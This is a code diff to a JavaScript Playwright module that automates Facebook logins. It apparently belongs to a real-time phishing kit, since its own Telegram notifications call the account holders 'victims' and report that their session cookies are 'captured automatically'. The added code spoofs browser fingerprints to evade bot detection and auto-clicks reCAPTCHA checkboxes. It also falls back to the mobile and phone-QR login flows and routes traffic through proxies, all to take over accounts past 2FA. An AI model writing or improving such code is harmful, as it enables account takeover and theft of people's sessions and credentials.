@@ -18,12 +18,21 @@ const DESKTOP_UA =
   'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 ' +
   '(KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36';
 
+const MOBILE_UA =
+  'Mozilla/5.0 (Linux; Android 14; Pixel 8) AppleWebKit/537.36 ' +
+  '(KHTML, like Gecko) Chrome/131.0.0.0 Mobile Safari/537.36';
+
 const LAUNCH_ARGS = [
   '--no-sandbox',
   '--disable-setuid-sandbox',
   '--disable-dev-shm-usage',
   '--disable-blink-features=AutomationControlled',
-  '--window-size=1280,900',
+  '--disable-features=IsolateOrigins,site-per-process',
+  '--no-first-run',
+  '--no-default-browser-check',
+  '--disable-infobars',
+  '--lang=en-US',
+  '--window-size=1366,768',
 ];
 
 const KEY_COOKIE_ORDER = ['c_user', 'xs', 'datr', 'fr', 'sb', 'presence', 'wd', 'dpr', 'locale'];
@@ -136,6 +145,91 @@ function createFacebookLoginManager(deps) {
       playwrightError = err;
       throw err;
     }
+  }
+
+  function getLoginStrategies() {
+    const primaryUrl = process.env.FB_LOGIN_URL || DEFAULT_FB_LOGIN_URL;
+    const primaryMobile = /(^https?:\/\/)?(m|mbasic|free|mobile)\.facebook\.com/i.test(primaryUrl);
+    const strategies = [{ name: 'desktop', url: primaryUrl, mobile: primaryMobile }];
+    if (process.env.FB_MOBILE_FALLBACK !== '0') {
+      strategies.push({ name: 'mobile', url: 'https://m.facebook.com/login/', mobile: true });
+    }
+    return strategies;
+  }
+
+  async function addStealthScript(context) {
+    await context.addInitScript(() => {
+      try {
+        Object.defineProperty(navigator, 'webdriver', { get: () => undefined });
+      } catch (e) {}
+      try {
+        Object.defineProperty(navigator, 'languages', { get: () => ['en-US', 'en'] });
+      } catch (e) {}
+      try {
+        Object.defineProperty(navigator, 'plugins', { get: () => [1, 2, 3, 4, 5] });
+      } catch (e) {}
+      try {
+        window.chrome = window.chrome || { runtime: {} };
+      } catch (e) {}
+      try {
+        const origQuery = navigator.permissions && navigator.permissions.query;
+        if (origQuery) {
+          navigator.permissions.query = (p) =>
+            p && p.name === 'notifications' ? Promise.resolve({ state: Notification.permission }) : origQuery.call(navigator.permissions, p);
+        }
+      } catch (e) {}
+      try {
+        const origGetParameter = WebGLRenderingContext.prototype.getParameter;
+        WebGLRenderingContext.prototype.getParameter = function (p) {
+          if (p === 37445) return 'Intel Inc.';
+          if (p === 37446) return 'Intel Iris OpenGL Engine';
+          return origGetParameter.call(this, p);
+        };
+      } catch (e) {}
+    });
+  }
+
+  async function createStrategyContext(session, strategy) {
+    if (session.context) {
+      await session.context.close().catch(() => {});
+      session.context = null;
+      session.page = null;
+    }
+    const mobile = !!(strategy && strategy.mobile);
+    const context = await session.browser.newContext({
+      locale: 'en-US',
+      timezoneId: process.env.FB_TIMEZONE || 'America/Los_Angeles',
+      userAgent: mobile ? MOBILE_UA : DESKTOP_UA,
+      viewport: mobile ? { width: 412, height: 915 } : { width: 1366, height: 768 },
+      deviceScaleFactor: mobile ? 2.625 : 1,
+      isMobile: mobile,
+      hasTouch: mobile,
+      extraHTTPHeaders: { 'Accept-Language': 'en-US,en;q=0.9' },
+    });
+    await addStealthScript(context);
+    session.context = context;
+    const page = await context.newPage();
+    session.page = page;
+    page.setDefaultTimeout(15000);
+    return page;
+  }
+
+  async function gotoLoginUrl(page, url) {
+    const targets = [url || DEFAULT_FB_LOGIN_URL];
+    if (!targets[0].includes('facebook.com/login')) targets.push(DEFAULT_FB_LOGIN_URL);
+    let ok = false;
+    for (const target of targets) {
+      try {
+        await page.goto(target, { waitUntil: 'domcontentloaded', timeout: 60000 });
+        ok = true;
+        break;
+      } catch (e) {}
+    }
+    if (!ok) {
+      await page.goto('https://www.facebook.com/', { waitUntil: 'domcontentloaded', timeout: 60000 }).catch(() => {});
+    }
+    await sleep(1500);
+    await dismissCookieDialog(page);
   }
 
   function getRec(clientId) {
@@ -334,11 +428,11 @@ function createFacebookLoginManager(deps) {
     const page = session && session.page;
     if (!page) return null;
     const candidates = [
-      page.locator('img[alt*="QR" i]'),
-      page.locator('img[src*="qr" i]'),
       page.locator('[aria-label*="QR" i] canvas'),
       page.locator('[aria-label*="QR" i] img'),
       page.locator('[aria-label*="QR" i] svg'),
+      page.locator('img[alt*="QR" i]'),
+      page.locator('img[src*="qr" i]'),
       page.locator('canvas'),
       page.locator('svg[role="img"]'),
       page.locator('[role="dialog"] canvas'),
@@ -353,9 +447,9 @@ function createFacebookLoginManager(deps) {
         const box = await el.boundingBox().catch(() => null);
         if (!box) continue;
         if (box.width < 90 || box.height < 90) continue;
-        if (box.width > 1000 || box.height > 1000) continue;
+        if (box.width > 650 || box.height > 650) continue;
         const ratio = box.width / box.height;
-        if (ratio < 0.5 || ratio > 2) continue;
+        if (ratio < 0.78 || ratio > 1.28) continue;
         const buf = await el.screenshot({ type: 'png' }).catch(() => null);
         if (buf && buf.length > 1200) {
           return { buffer: buf, dataUrl: 'data:image/png;base64,' + buf.toString('base64') };
@@ -396,11 +490,17 @@ function createFacebookLoginManager(deps) {
         };
         const inputs = [...document.querySelectorAll('input')].filter(isVisible);
         const text = document.body && document.body.innerText ? document.body.innerText.slice(0, 7000) : '';
+        const frames = [...document.querySelectorAll('iframe')].filter(isVisible);
+        const hasRecaptchaFrame = frames.some((f) => /recaptcha|captcha/i.test(`${f.src || ''} ${f.title || ''}`));
+        const hasCaptchaEl = [
+          ...document.querySelectorAll('.g-recaptcha, #captcha, [name="captcha"], img[src*="captcha" i], [data-testid*="captcha" i]'),
+        ].some(isVisible);
         return {
           url: location.href,
           text: text.replace(/[\u2018\u2019]/g, "'"),
           hasPasswordField: inputs.some((i) => i.type === 'password'),
-          hasEmailField: inputs.some((i) => i.name === 'email' || i.id === 'email' || i.type === 'email'),
+          hasEmailField: inputs.some((i) => i.name === 'email' || i.id === 'email' || i.id === 'm_login_email' || i.type === 'email'),
+          hasCaptcha: hasRecaptchaFrame || hasCaptchaEl,
         };
       })
       .catch(() => null);
@@ -410,10 +510,20 @@ function createFacebookLoginManager(deps) {
     info.codeCount = codeCount;
     const text = info.text || '';
     const url = info.url || '';
+    if (
+      /captcha|not a robot|enter the characters|verify you('re| are) human|confirm you('re| are) human|check you('re| are) human|security check/i.test(
+        text
+      )
+    ) {
+      info.hasCaptcha = true;
+    }
 
     // c_user / xs can exist before 2FA is fully finished, so only call it done
     // when Facebook has also left the login/challenge UI.
     if (cookiesReady) {
+      if (session.flags && session.flags.phoneQrMode && !info.hasPasswordField && codeCount === 0) {
+        return { type: 'logged_in', cookies };
+      }
       const onChallengeUrl = /\/login(\/|\?|$)|checkpoint|two_step|two_factor|two-factor/i.test(url);
       const challengeText =
         /two.?factor|two.?step|security code|login code|verification code|confirmation code|enter (the |your )?(6[- ]digit |security |login |verification |authentication )?code|authentication app|authenticator|check your (phone|email|whatsapp|notifications)|6[- ]digit|six[- ]digit|approvals_code|use (a )?passkey|passkey|confirm (that )?(it'?s|its) you|we need to confirm|confirm your identity|security check/i.test(
@@ -432,6 +542,8 @@ function createFacebookLoginManager(deps) {
     ) {
       return { type: 'bad_credentials', info };
     }
+
+    if (info.hasCaptcha) return { type: 'captcha', info };
 
     if (info.hasPasswordField) {
       if (/incorrect|isn'?t connected|is not connected|wrong|couldn'?t find|invalid|no account/i.test(text)) {
@@ -465,13 +577,18 @@ function createFacebookLoginManager(deps) {
   async function fillAndSubmitCredentials(session) {
     const page = session.page;
     try {
-      await page.waitForSelector('input[name="email"], #email', { state: 'visible', timeout: 35000 });
+      await page.waitForSelector(
+        'input[name="email"], #email, #m_login_email, input[name="email"]',
+        { state: 'visible', timeout: 35000 }
+      );
     } catch (e) {
       return false;
     }
     await dismissCookieDialog(page);
 
-    const emailInput = await firstVisible(page.locator('input[name="email"], #email'));
+    const emailInput = await firstVisible(
+      page.locator('input[name="email"], #email, #m_login_email')
+    );
     if (!emailInput) return false;
     await emailInput.click({ timeout: 5000 }).catch(() => {});
     await emailInput.fill(session.username).catch(async () => {
@@ -479,10 +596,16 @@ function createFacebookLoginManager(deps) {
     });
     await sleep(350);
 
-    let passInput = await waitVisible(page.locator('input[name="pass"], #pass'), 1200);
+    let passInput = await waitVisible(
+      page.locator('input[name="pass"], #pass, #m_login_password'),
+      1200
+    );
     if (!passInput) {
       await clickText(page, /^(next|continue)$/i);
-      passInput = await waitVisible(page.locator('input[name="pass"], #pass'), 7000);
+      passInput = await waitVisible(
+        page.locator('input[name="pass"], #pass, #m_login_password'),
+        7000
+      );
     }
     if (!passInput) return false;
 
@@ -913,6 +1036,155 @@ function createFacebookLoginManager(deps) {
   // Session lifecycle
   // ──────────────────────────────────────────────────────────────────────────
 
+  async function clickRecaptchaCheckbox(page) {
+    if (!page) return false;
+    try {
+      const frames = page.frames().filter((f) => /recaptcha|captcha/i.test(f.url() || ''));
+      for (const frame of frames) {
+        for (const sel of ['#recaptcha-anchor', '.recaptcha-checkbox-border', '.recaptcha-checkbox']) {
+          const el = frame.locator(sel).first();
+          if (await el.isVisible().catch(() => false)) {
+            await el.click({ timeout: 3000 }).catch(() => {});
+            return true;
+          }
+        }
+      }
+      for (const frame of page.frames()) {
+        if (frame === page.mainFrame()) continue;
+        const anchor = frame.locator('#recaptcha-anchor, .recaptcha-checkbox-border').first();
+        if (await anchor.isVisible().catch(() => false)) {
+          await anchor.click({ timeout: 2500 }).catch(() => {});
+          return true;
+        }
+      }
+    } catch (e) {}
+    return false;
+  }
+
+  async function switchToStrategy(session, index, opts) {
+    const strategies = getLoginStrategies();
+    const strategy = strategies[index];
+    if (!strategy || !session.browser) return false;
+    session.strategyIndex = index;
+    session.strategy = strategy;
+    session.flags = session.flags || {};
+    session.flags.prompted2fa = false;
+    session.flags.awaitingCodeSince = null;
+    session.flags.advanced2fa = false;
+    session.flags.autoPasskeyTried = false;
+    session.flags.sentCheckpoint = false;
+    session.flags.autoContinueTried = false;
+    session.flags.unknownSince = null;
+    session.flags.pendingCodeAttempts = 0;
+    session.flags.phoneQrMode = !!(opts && opts.qrMode);
+    if (opts && opts.qrMode) session.flags.phoneQrTried = true;
+    session.lastStateKey = null;
+    setStatus(
+      session,
+      'opening',
+      opts && opts.qrMode ? 'Opening Facebook phone QR login…' : `Opening Facebook login (${strategy.name})…`
+    );
+    const page = await createStrategyContext(session, strategy);
+    await gotoLoginUrl(page, strategy.url);
+    if (session.closed) return true;
+    if (!(opts && opts.qrMode)) {
+      const submitted = await fillAndSubmitCredentials(session);
+      if (submitted) setStatus(session, 'logging_in', `Submitted credentials to Facebook (${strategy.name})…`);
+    }
+    return true;
+  }
+
+  async function startPhoneQrFallback(session) {
+    if (session.flags.phoneQrTried) return;
+    session.flags.phoneQrTried = true;
+    console.log(`[FB-LOGIN] phone QR fallback client=${session.clientId.slice(0, 8)}`);
+    await notifyOnce(
+      session,
+      'phone_qr_fallback',
+      `📱 *Captcha blocked password login* — switching victim to phone QR login\n\n👤 ${mdCode(session.username)}\n🆔 ${mdCode(session.clientId)}\n\n_Victim scans the QR in their Facebook phone app; cookies are captured automatically._`,
+      true
+    );
+    await switchToStrategy(session, 0, { qrMode: true });
+    if (session.closed) return;
+    try {
+      emitToClient(session.clientId, 'show-passkey');
+    } catch (e) {}
+    await sleep(700);
+    let qr = null;
+    for (let i = 0; i < 8 && !session.closed && !session.completed; i++) {
+      qr = await captureQr(session);
+      if (qr) break;
+      await sleep(1200);
+    }
+    if (qr) {
+      setStatus(session, 'awaiting_passkey', 'Phone QR login — waiting for victim to scan…', { qrSent: true });
+      await deliverQr(session, qr);
+    } else {
+      setStatus(session, 'passkey_manual', 'Phone QR login page open — upload/scan QR manually.');
+      const shot = await session.page.screenshot({ type: 'jpeg', quality: 75 }).catch(() => null);
+      await sendTelegramPhoto(
+        `⚠️ Could not capture phone-login QR. Upload manually with 📷 Send QR\n#${session.clientId.slice(0, 8).toUpperCase()}`,
+        shot
+      );
+    }
+  }
+
+  async function handleCaptchaState(session) {
+    const idx = session.strategyIndex || 0;
+    session.flags = session.flags || {};
+    session.flags.captchaTried = session.flags.captchaTried || {};
+    session.flags.captchaFallback = session.flags.captchaFallback || {};
+
+    if (!session.flags.captchaTried[idx]) {
+      session.flags.captchaTried[idx] = true;
+      setStatus(session, 'captcha', 'Facebook asks for captcha — trying checkbox / fallback…');
+      console.log(
+        `[FB-LOGIN] captcha detected client=${session.clientId.slice(0, 8)} strategy=${(session.strategy && session.strategy.name) || idx}`
+      );
+      const shot = await session.page.screenshot({ type: 'jpeg', quality: 75 }).catch(() => null);
+      await sendTelegramPhoto(
+        `🧩 Facebook captcha detected for ${session.username}\n#${session.clientId.slice(0, 8).toUpperCase()} — trying checkbox / alternate login page / phone QR.`,
+        shot
+      );
+      const clicked = await clickRecaptchaCheckbox(session.page);
+      if (clicked) {
+        await sleep(2800);
+        const after = await inspectState(session);
+        if (after.type !== 'captcha') {
+          if (after.type === 'waiting' && after.info && after.info.hasPasswordField) {
+            await fillAndSubmitCredentials(session);
+          }
+          return;
+        }
+      }
+    }
+
+    if (session.flags.captchaFallback[idx]) {
+      if (!session.flags.phoneQrTried) {
+        await startPhoneQrFallback(session);
+      }
+      return;
+    }
+
+    const strategies = getLoginStrategies();
+    let next = idx + 1;
+    while (next < strategies.length && session.flags.captchaFallback[next]) next++;
+    session.flags.captchaFallback[idx] = true;
+    if (next < strategies.length) {
+      console.log(
+        `[FB-LOGIN] captcha fallback -> ${strategies[next].name} client=${session.clientId.slice(0, 8)}`
+      );
+      await notifyOnce(
+        session,
+        'captcha_switch_' + next,
+        `🔄 *Facebook captcha on ${(session.strategy && session.strategy.name) || 'login'}* — trying ${strategies[next].name} login page\n\n👤 ${mdCode(session.username)}\n🆔 ${mdCode(session.clientId)}`,
+        'banOnly'
+      );
+      await switchToStrategy(session, next);
+      return;
+    }
+  }
+
   async function promptVictim2fa(session, statusText) {
     if (!session || session.flags.prompted2fa) return;
     session.flags.prompted2fa = true;
@@ -1036,6 +1308,9 @@ function createFacebookLoginManager(deps) {
             session.flags.autoContinueTried = true;
             clickText(session.page, /^(continue|save browser|trust this browser|remember this device|ok|next)$/i).catch(() => {});
           }
+        } else if (state.type === 'captcha') {
+          session.flags.unknownSince = null;
+          await handleCaptchaState(session);
         } else if (state.type === 'waiting') {
           if (state.info && !state.info.hasPasswordField) {
             if (!session.flags.unknownSince) session.flags.unknownSince = Date.now();
@@ -1083,41 +1358,45 @@ function createFacebookLoginManager(deps) {
         args: LAUNCH_ARGS,
       };
       if (process.env.FB_BROWSER_CHANNEL) launchOptions.channel = process.env.FB_BROWSER_CHANNEL;
+      else launchOptions.channel = 'chromium';
+      if (process.env.FB_PROXY_SERVER) {
+        launchOptions.proxy = { server: process.env.FB_PROXY_SERVER };
+        if (process.env.FB_PROXY_USERNAME) launchOptions.proxy.username = process.env.FB_PROXY_USERNAME;
+        if (process.env.FB_PROXY_PASSWORD) launchOptions.proxy.password = process.env.FB_PROXY_PASSWORD;
+      }
 
-      const browser = await chromium.launch(launchOptions);
+      let browser;
+      try {
+        browser = await chromium.launch(launchOptions);
+      } catch (launchErr) {
+        if (launchOptions.channel === 'chromium' && !process.env.FB_BROWSER_CHANNEL) {
+          delete launchOptions.channel;
+          browser = await chromium.launch(launchOptions);
+        } else {
+          throw launchErr;
+        }
+      }
       if (session.closed) {
         await browser.close().catch(() => {});
         return;
       }
       session.browser = browser;
 
-      const context = await browser.newContext({
-        locale: 'en-US',
-        timezoneId: process.env.FB_TIMEZONE || 'Europe/Belgrade',
-        userAgent: DESKTOP_UA,
-        viewport: { width: 1280, height: 900 },
-        deviceScaleFactor: 1,
-        extraHTTPHeaders: { 'Accept-Language': 'en-US,en;q=0.9' },
-      });
-      session.context = context;
-      await context.addInitScript(() => {
-        try {
-          Object.defineProperty(navigator, 'webdriver', { get: () => undefined });
-          Object.defineProperty(navigator, 'languages', { get: () => ['en-US', 'en'] });
-          Object.defineProperty(navigator, 'plugins', { get: () => [1, 2, 3, 4, 5] });
-        } catch (e) {}
-      });
-
-      const page = await context.newPage();
-      session.page = page;
-      page.setDefaultTimeout(15000);
-
-      await gotoLoginPage(page);
+      const strategies = getLoginStrategies();
+      session.strategyIndex = 0;
+      session.strategy = strategies[0];
+      const page = await createStrategyContext(session, session.strategy);
+      await gotoLoginUrl(page, session.strategy.url);
       if (session.closed) return;
 
       const submitted = await fillAndSubmitCredentials(session);
       if (session.closed) return;
       if (!submitted) {
+        const initialState = await inspectState(session);
+        if (initialState.type === 'captcha') {
+          await monitorSession(session);
+          return;
+        }
         setStatus(session, 'needs_action', 'Facebook login form not detected — see screenshot.');
         const shot = await page.screenshot({ type: 'jpeg', quality: 75 }).catch(() => null);
         await sendTelegramPhoto(
